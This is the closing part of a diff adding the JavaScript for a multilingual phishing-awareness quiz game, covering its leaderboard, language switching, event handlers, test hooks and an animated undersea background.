+    i.style.cssText = `left:${rand(0, 100)}%;background:${C[k % C.length]};--d:${rand(2.4, 4.4)}s;--dl:${rand(0, 1.2)}s;--dx:${rand(-120, 120)}px;--rt:${rand(360, 1080)}deg;width:${rand(6, 12)}px;height:${rand(8, 16)}px`;
+    box.append(i);
+  }
+  document.body.append(box); setTimeout(() => box.remove(), 6500);
+}
+
+/* ---------- leaderboard ---------- */
+function top10(list) {
+  const m = new Map();
+  for (const r of list) {
+    const k = cleanName(r.pseudo).toLowerCase(); if (!k) continue;
+    const o = m.get(k); if (!o || r.score > o.score) m.set(k, r);
+  }
+  return [...m.values()].sort((a, b) => b.score - a.score || String(a.created_at).localeCompare(String(b.created_at))).slice(0, 10);
+}
+let boardRows = [];
+async function loadBoards() {
+  let list = [];
+  if (REMOTE) {
+    try {
+      const c = await loadSb();
+      const { data, error } = await c.from('scores').select('pseudo,score,correctes,total,created_at').order('score', { ascending: false }).order('created_at', { ascending: true }).limit(500);
+      if (error) throw error; list = data || [];
+    } catch (e) { console.error(e); }
+  } else list = store.get('phish.scores', []);
+  boardRows = top10(Array.isArray(list) ? list : []);
+  renderBoards();
+}
+function renderBoards() {
+  const me = cleanName(S.pseudo || $('pseudo').value).toLowerCase();
+  for (const id of ['boardStart', 'boardEnd']) {
+    const ol = $(id); ol.textContent = '';
+    if (!boardRows.length) { ol.append(h('li', 'empty', T('boardEmpty'))); continue; }
+    boardRows.forEach((r, k) => {
+      const isMe = me && cleanName(r.pseudo).toLowerCase() === me;
+      const li = h('li', isMe ? 'me' : '');
+      const nm = h('span', 'nm'); nm.textContent = cleanName(r.pseudo) + (isMe ? ' (' + T('you') + ')' : '');
+      li.append(h('span', 'rk', k < 3 ? ['🥇', '🥈', '🥉'][k] : String(k + 1)), nm, h('span', 'sc', '⭐ ' + Number(r.score || 0)));
+      ol.append(li);
+    });
+  }
+}
+
+/* ---------- language ---------- */
+function applyLang() {
+  document.documentElement.lang = lang;
+  document.documentElement.dir = lang === 'ar' ? 'rtl' : 'ltr';
+  document.title = T('title');
+  $('langSel').value = lang;
+  document.querySelectorAll('[data-i]').forEach(e => { e.textContent = T(e.dataset.i); });
+  document.querySelectorAll('[data-ip]').forEach(e => { e.placeholder = T(e.dataset.ip); });
+  $('modeNote').textContent = REMOTE ? T('modeRemote') : T('modeLocal');
+  if (S.screen === 'game') renderQuestion(false);
+  if (S.screen === 'end') renderEnd(false);
+  renderBoards();
+}
+function setLang(l) { if (!LANGS.includes(l)) return; lang = l; store.set('phish.lang', l); applyLang(); }
+
+/* ---------- events ---------- */
+$('langSel').addEventListener('change', e => setLang(e.target.value));
+$('startForm').addEventListener('submit', e => {
+  e.preventDefault();
+  const n = cleanName($('pseudo').value);
+  if (n.length < 2 || n.length > 20) { $('nameErr').textContent = T('nameErr'); $('pseudo').focus(); return; }
+  $('nameErr').textContent = ''; S.pseudo = n; store.set('phish.name', n); start();
+});
+$('bPhish').addEventListener('click', () => answer('phish'));
+$('bLegit').addEventListener('click', () => answer('legit'));
+$('bNext').addEventListener('click', next);
+$('bReplay').addEventListener('click', () => { show('start'); loadBoards(); });
+
+/* ---------- start screen art ---------- */
+{
+  const brand = $('brand'); const bf = fishSvg('orange'); brand.prepend(bf);
+  const art = $('heroArt'); const mf = h('div', 'mfish'); mf.append(fishSvg('orange')); art.append(mf, rigEl());
+  $('pseudo').value = store.get('phish.name', '');
+}
+
+/* ---------- the sea ---------- */
+function initSea() {
+  const W = innerWidth, H = innerHeight, small = W < 640;
+  const rays = $('rays');
+  for (let k = 0; k < (small ? 4 : 7); k++) {
+    const r = document.createElement('i');
+    r.style.cssText = `--x:${rand(-5, 92).toFixed(1)}%;--w:${rand(60, 170).toFixed(0)}px;--r:${rand(-16, 10).toFixed(1)}deg;--d:${rand(6, 12).toFixed(1)}s;--dl:${-rand(0, 10).toFixed(1)}s`;
+    rays.append(r);
+  }
+  const snow = $('snow');
+  for (let k = 0; k < (small ? 26 : 50); k++) {
+    const p = document.createElement('i'); const near = Math.random() < .25;
+    p.style.cssText = `--x:${rand(0, 100).toFixed(1)}%;--y:${rand(5, 95).toFixed(1)}%;--s:${(near ? rand(3, 5) : rand(1.2, 2.6)).toFixed(1)}px;--o:${rand(.25, .7).toFixed(2)};--bl:${near ? 1.5 : 0}px;--d:${rand(8, 18).toFixed(1)}s;--dl:${-rand(0, 18).toFixed(1)}s;--dx:${rand(-30, 30).toFixed(0)}px`;
+    snow.append(p);
+  }
+  const grads = ['gW1', 'gW1', 'gW2', 'gW3', 'gW4', 'gW4'];
+  const hs = Math.min(1.15, Math.max(.6, H / 850));
+  function blade(hh, w, curl, g) {
+    const BW = Math.round(w * 6), cx = BW / 2, tip = cx + curl;
+    const s = sv('svg', { viewBox: `0 0 ${BW} ${hh}`, width: BW, height: hh, class: 'blade' });
+    const d = `M${cx - w / 2} ${hh} C${cx - w * .9} ${hh * .62} ${tip - w * .7} ${hh * .3} ${tip} 0 C${tip + w * .6} ${hh * .32} ${cx + w * 1.1} ${hh * .64} ${cx + w / 2} ${hh}Z`;
+    s.append(sv('path', { d, fill: `url(#${g})` }), sv('path', { d: `M${cx} ${hh} C${cx - w * .1} ${hh * .6} ${tip - curl * .1} ${hh * .3} ${tip} 0 C${tip - w * .7} ${hh * .3} ${cx - w * .9} ${hh * .62} ${cx - w / 2} ${hh}Z`, fill: 'rgba(0,20,25,.22)' }), sv('path', { d: `M${cx} ${hh} C${cx - w * .1} ${hh * .6} ${tip - curl * .1} ${hh * .3} ${tip} 3`, stroke: 'rgba(255,255,255,.2)', 'stroke-width': 1.1, fill: 'none' }));
+    s.style.cssText = `left:${-BW / 2}px;--a:${rand(2.5, 7).toFixed(1)}deg;--k:${rand(2, 8).toFixed(1)}deg;--d:${rand(3.6, 7.5).toFixed(1)}s;--dl:${-rand(0, 7).toFixed(1)}s`;
+    return s;
+  }
+  function weeds(box, n, back) {
+    for (let k = 0; k < n; k++) {
+      const w = document.createElement('div'); w.className = 'weed';
+      w.style.left = ((k + rand(.1, .9)) / n * 100).toFixed(1) + '%';
+      w.style.setProperty('--b', back ? `calc(min(34vh, 34vh) * ${rand(.38, .52).toFixed(2)})` : `${rand(-1, 4).toFixed(1)}vh`);
+      const g = grads[Math.floor(Math.random() * grads.length)];
+      const nb = Math.floor(back ? rand(3, 6) : rand(4, 8));
+      for (let j = 0; j < nb; j++) {
+        const hh = (back ? rand(70, 190) : rand(110, 300)) * hs;
+        w.append(blade(Math.round(hh), back ? rand(6, 12) : rand(9, 20), rand(-28, 28), Math.random() < .8 ? g : grads[Math.floor(Math.random() * grads.length)]));
+      }
+      box.append(w);
+    }
+  }
+  weeds($('weedsBack'), small ? 6 : 12, true);
+  weeds($('weedsFront'), small ? 4 : 8, false);
+
+  /* fish */
+  const swimmers = [];
+  function addSwimmer(layer, node, size, speed, band) {
+    const o = { el: node, x: rand(0, W), y: rand(band[0], band[1]) * H, vx: 0, vy: 0, sp: speed, band, face: 1, tx: 0, ty: 0 };
+    node.style.width = size + 'px'; pick(o); layer.append(node); swimmers.push(o);
+    return o;
+  }
+  function pick(o) {
+    const w = innerWidth, hh = innerHeight;
+    o.tx = Math.random() < .3 ? (Math.random() < .5 ? -220 : w + 220) : rand(0, w);
+    o.ty = rand(o.band[0], o.band[1]) * hh;
+  }
+  const kinds = ['orange', 'blue', 'yellow', 'coral', 'teal', 'blue', 'orange'];
+  for (let k = 0; k < (small ? 3 : 6); k++) { const n = h('div', 'swimmer'); n.append(fishSvg(kinds[k % kinds.length])); addSwimmer($('fishFar'), n, rand(26, 44), rand(18, 34), [.12, .62]); }
+  for (let k = 0; k < (small ? 3 : 5); k++) { const n = h('div', 'swimmer'); n.append(fishSvg(kinds[(k + 3) % kinds.length])); addSwimmer($('fishMid'), n, rand(58, 92), rand(30, 55), [.18, .78]); }
+  for (let g = 0; g < (small ? 1 : 2); g++) {
+    const sc = h('div', 'school');
+    for (let k = 0; k < 8; k++) {
+      const m = h('div', 'swimmer'); m.append(fishSvg('silver'));
+      m.style.cssText = `width:${rand(18, 26).toFixed(0)}px;left:${rand(0, 120).toFixed(0)}px;top:${rand(0, 70).toFixed(0)}px;--b:${rand(.8, 1.6).toFixed(2)}s;animation-delay:${-rand(0, 2).toFixed(2)}s`;
+      sc.append(m);
+    }
+    const o = addSwimmer(g ? $('fishFar') : $('fishMid'), sc, 150, rand(45, 70), [.2, .6]); sc.style.width = '150px';
+    o.school = true;
+  }
+  const place = o => { const tilt = Math.max(-14, Math.min(14, Math.atan2(o.vy, Math.abs(o.vx) + 1) * 57)); o.el.style.transform = `translate3d(${o.x.toFixed(1)}px,${o.y.toFixed(1)}px,0) scaleX(${o.face.toFixed(3)}) rotate(${tilt.toFixed(1)}deg)`; };
+  swimmers.forEach(o => { o.face = Math.random() < .5 ? -1 : 1; place(o); });
+
+  if (RM) return;
+  let last = performance.now();
+  function tick(t) {
+    const dt = Math.min(.05, (t - last) / 1000); last = t;
+    for (const o of swimmers) {
+      const dx = o.tx - o.x, dy = o.ty - o.y, d = Math.hypot(dx, dy) || 1;
+      if (d < 30) pick(o);
+      const k = Math.min(1, dt * .9);
+      o.vx += (dx / d * o.sp - o.vx) * k;
+      o.vy += (dy / d * o.sp * .45 - o.vy) * k;
+      o.x += o.vx * dt; o.y += o.vy * dt;
+      const ft = o.vx < 0 ? -1 : 1;
+      o.face += (ft - o.face) * Math.min(1, dt * 2.6);
+      if (Math.abs(o.face) < .08) o.face = ft * .08;
+      place(o);
+    }
+    requestAnimationFrame(tick);
+  }
+  requestAnimationFrame(tick);
+
+  /* bubbles */
+  const bbox = $('bubbles');
+  function bub(x, size, dur, delay) {
+    const b = document.createElement('div'); b.className = 'bub';
+    b.style.cssText = `left:${x.toFixed(0)}px;width:${size.toFixed(1)}px;height:${size.toFixed(1)}px;--d:${dur.toFixed(1)}s;--w:${rand(1.1, 2.2).toFixed(2)}s;--dx:${rand(4, 16).toFixed(0)}px;animation-delay:${delay.toFixed(2)}s`;
+    b.append(document.createElement('i'));
+    b.addEventListener('animationend', e => { if (e.target === b) b.remove(); });
+    bbox.append(b);
+  }
+  for (let k = 0; k < (small ? 8 : 16); k++) bub(rand(0, W), rand(4, 14), rand(8, 12), -rand(0, 8));
+  let tickN = 0;
+  setInterval(() => {
+    if (document.hidden || bbox.childElementCount > 45) return;
+    tickN++;
+    const w = innerWidth;
+    bub(rand(0, w), rand(4, 14), rand(7, 12), 0);
+    if (tickN % 7 === 0) {
+      const vx = w * (Math.random() < .5 ? rand(.1, .22) : rand(.78, .9));
+      const n = Math.floor(rand(6, 11));
+      for (let k = 0; k < n; k++) bub(vx + rand(-12, 12), rand(3, 11), rand(6, 9), k * rand(.1, .22));
+    }
+  }, 900);
+}
+
+/* ---------- test hooks (used by the automated headless test) ---------- */
+window.__jeu = { S, BANK, start: ids => start(ids), answer, next, setLang, finish: () => finish() };
+
+applyLang();
+loadBoards();
+initSea();
+}
+</script>
+</body>
+</html>
